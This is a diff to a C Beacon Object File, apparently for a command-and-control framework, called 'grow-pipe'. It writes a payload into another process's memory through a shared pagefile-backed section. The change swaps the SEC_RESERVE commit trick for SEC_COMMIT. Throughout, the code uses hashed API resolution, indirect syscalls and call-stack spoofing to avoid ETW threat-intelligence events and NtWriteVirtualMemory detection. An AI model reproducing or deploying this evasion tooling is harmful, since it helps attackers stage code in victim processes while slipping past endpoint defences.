@@ -1,17 +1,18 @@
 /*
- * grow-pipe -- Covert cross-process data transfer via SEC_RESERVE
- *              section commit propagation.
+ * grow-pipe -- Covert cross-process data transfer via shared
+ *              pagefile-backed section.
  *
  * Novel primitive chain:
  *
- *   Creates a pagefile-backed section with SEC_RESERVE (zero initial
- *   commit charge), maps ViewShare views into both the local and target
- *   process, then commits pages locally with NtAllocateVirtualMemory
- *   MEM_COMMIT.  Committed pages propagate automatically to the
- *   target's view -- an undocumented cross-process behavior of
- *   SEC_RESERVE sections on Windows 10/11.  Data written to the local
- *   view is immediately readable from the target's view through shared
- *   physical pages.
+ *   Creates a pagefile-backed section with SEC_COMMIT, maps ViewShare
+ *   views into both the local and target process.  Data written to the
+ *   local view is immediately readable from the target's view through
+ *   shared physical pages (prototype PTE sharing).
+ *
+ *   On builds prior to 29728, SEC_RESERVE with local MEM_COMMIT also
+ *   propagated committed pages to the remote view.  Build 29728+
+ *   changed this behavior (local commits become private), so the BOF
+ *   now uses SEC_COMMIT for reliable cross-build operation.
  *
  *   This achieves cross-process data transfer without:
  *   - NtWriteVirtualMemory  (no WRITEVM_REMOTE ETW-TI event)
@@ -75,15 +76,10 @@ typedef struct {
  * Constants
  * ====================================================================== */
 
-#ifndef SEC_RESERVE
-#define SEC_RESERVE  0x10000000u
+#ifndef SEC_COMMIT
+#define SEC_COMMIT   0x8000000u
 #endif
 
-#ifndef MEM_COMMIT
-#define MEM_COMMIT   0x00001000u
-#endif
-
-#define BOF_PAGE_SZ  0x1000u     /* 4KB page size               */
 #define BOF_ALLOC_G  0x10000u    /* 64KB allocation granularity  */
 
 /* ======================================================================
@@ -98,7 +94,6 @@ typedef struct {
  * Additional DJB2 hash constants (APIs not already in resolve.h)
  * ====================================================================== */
 
-#define H_NtAllocateVirtualMemory   0x6793c34cu
 #define H_NtOpenProcess             0x5003c058u
 
 /* Non-zero init -- stability.  Volatile for cli4bofs EAX zeroing. */
@@ -152,7 +147,6 @@ void go(char *args, int len)
     SC_ENTRY    sc_cs;     /* NtCreateSection            */
     SC_ENTRY    sc_mv;     /* NtMapViewOfSection          */
     SC_ENTRY    sc_uv;     /* NtUnmapViewOfSection        */
-    SC_ENTRY    sc_av;     /* NtAllocateVirtualMemory     */
     SC_ENTRY    sc_op;     /* NtOpenProcess               */
     SC_ENTRY    sc_cl;     /* NtClose                     */
 
@@ -162,7 +156,6 @@ void go(char *args, int len)
     PVOID       remoteView = NULL;
     SIZE_T      viewSz     = 0;
     SIZE_T      secMax;
-    SIZE_T      commitSz;
     LARGE_INTEGER secSz;
     BOF_OA      oa;
     BOF_CID     cid;
@@ -199,7 +192,6 @@ void go(char *args, int len)
     if (!sc_resolve(ntdll, H_NtCreateSection,           &sc_cs) ||
         !sc_resolve(ntdll, H_NtMapViewOfSection,        &sc_mv) ||
         !sc_resolve(ntdll, H_NtUnmapViewOfSection,      &sc_uv) ||
-        !sc_resolve(ntdll, H_NtAllocateVirtualMemory,   &sc_av) ||
         !sc_resolve(ntdll, H_NtOpenProcess,             &sc_op) ||
         !sc_resolve(ntdll, H_NtClose,                   &sc_cl)) {
         BeaconPrintf(CALLBACK_ERROR, "NT resolve failed");
@@ -214,16 +206,20 @@ void go(char *args, int len)
     init_spoof(sc_cl.fn_addr);
 
     /* ---- Compute sizes --------------------------------------------- */
-    commitSz = round_up((SIZE_T)payloadLen, BOF_PAGE_SZ);
-    secMax   = round_up(commitSz, BOF_ALLOC_G);
+    secMax = round_up((SIZE_T)payloadLen, BOF_ALLOC_G);
     if (secMax < BOF_ALLOC_G) secMax = BOF_ALLOC_G;
 
     /* ================================================================
-     * Step 1: NtCreateSection -- SEC_RESERVE, pagefile-backed.
+     * Step 1: NtCreateSection -- SEC_COMMIT, pagefile-backed.
      *
-     * FileHandle = NULL -> pagefile-backed.  SEC_RESERVE defers page
-     * commit until NtAllocateVirtualMemory(MEM_COMMIT) on the view.
-     * Zero initial commit charge.
+     * FileHandle = NULL -> pagefile-backed.  SEC_COMMIT allocates
+     * committed pages immediately.  Both views share the same
+     * physical pages through prototype PTEs.
+     *
+     * Prior versions used SEC_RESERVE + local MEM_COMMIT, relying on
+     * undocumented commit propagation across ViewShare mappings.
+     * Build 29728 changed that behavior (local commits become private
+     * pages), so SEC_COMMIT is used for reliable operation.
      * ================================================================ */
     secSz.QuadPart = (LONGLONG)secMax;
     st = ISYSCALL7(&sc_cs,
@@ -232,7 +228,7 @@ void go(char *args, int len)
         NULL,                               /* ObjectAttributes       */
         &secSz,
         PAGE_READWRITE,
-        SEC_RESERVE,
+        SEC_COMMIT,
         NULL);                              /* FileHandle = NULL      */
     if (st != 0) {
         BeaconPrintf(CALLBACK_ERROR, "e1: 0x%08lx", (unsigned long)st);
@@ -242,9 +238,8 @@ void go(char *args, int len)
     /* ================================================================
      * Step 2: Map view in current process.
      *
-     * Entire view is MEM_RESERVE, type MEM_MAPPED (0x40000).
-     * CommitSize = 0 -> no initial commit.
-     * AllocationType = 0 (not MEM_RESERVE -- validated requirement).
+     * Pages are committed (SEC_COMMIT), type MEM_MAPPED (0x40000).
+     * Both local and remote views share the same physical pages.
      * ================================================================ */
     localView = NULL;
     viewSz    = secMax;
@@ -313,41 +308,15 @@ void go(char *args, int len)
     }
 
     /* ================================================================
-     * Step 5: Commit pages in local view.
-     *
-     * NtAllocateVirtualMemory(NtCurrentProcess(), MEM_COMMIT) on our
-     * own mapped view.  This is a LOCAL operation -- no ALLOCVM_REMOTE
-     * ETW-TI event fires.
-     *
-     * UNDOCUMENTED BEHAVIOR: committed pages automatically propagate
-     * to the target's ViewShare mapping.  The target sees MEM_COMMIT
-     * state and can read the data without calling
-     * NtAllocateVirtualMemory itself.
-     * Confirmed on Windows 11 Pro 10.0.26300.
-     * ================================================================ */
-    {
-        PVOID  commitBase = localView;
-        SIZE_T commitSize = commitSz;
-        st = ISYSCALL6(&sc_av,
-            (HANDLE)(LONG_PTR)-1,           /* NtCurrentProcess       */
-            &commitBase,
-            0,                              /* ZeroBits               */
-            &commitSize,
-            MEM_COMMIT,
-            PAGE_READWRITE);
-        if (st != 0) {
-            BeaconPrintf(CALLBACK_ERROR, "e5: 0x%08lx", (unsigned long)st);
-            goto cleanup;
-        }
-    }
-
-    /* ================================================================
-     * Step 6: Write data to local view.
+     * Step 5: Write data to local view.
      *
      * Pure memory operation within our own address space.
      * No NtWriteVirtualMemory, no IRPs, no ETW-TI events.
-     * Data is immediately visible in the target's view through
-     * shared physical pages (immediate cache coherence).
+     * SEC_COMMIT pages are shared through prototype PTEs, so data
+     * written here is immediately visible in the target's view
+     * (cache-coherent shared physical pages).
+     *
+     * Confirmed on Windows 11 Pro 10.0.29728.
      * ================================================================ */
     bof_cpy((volatile BYTE *)localView, (const BYTE *)payload,
             (SIZE_T)payloadLen);
@@ -357,7 +326,9 @@ void go(char *args, int len)
 
     /* Unmap local view, close handles.
      * Remote view stays mapped -- receiver reads from remoteView.
-     * Kernel section object survives via the remote mapping refcount. */
+     * Section object survives via the remote mapping refcount.
+     * With SEC_COMMIT, shared pages persist through prototype PTEs
+     * regardless of local view or handle state. */
     ISYSCALL2(&sc_uv, (HANDLE)(LONG_PTR)-1, localView);
     localView = NULL;
     ISYSCALL1(&sc_cl, hProc);
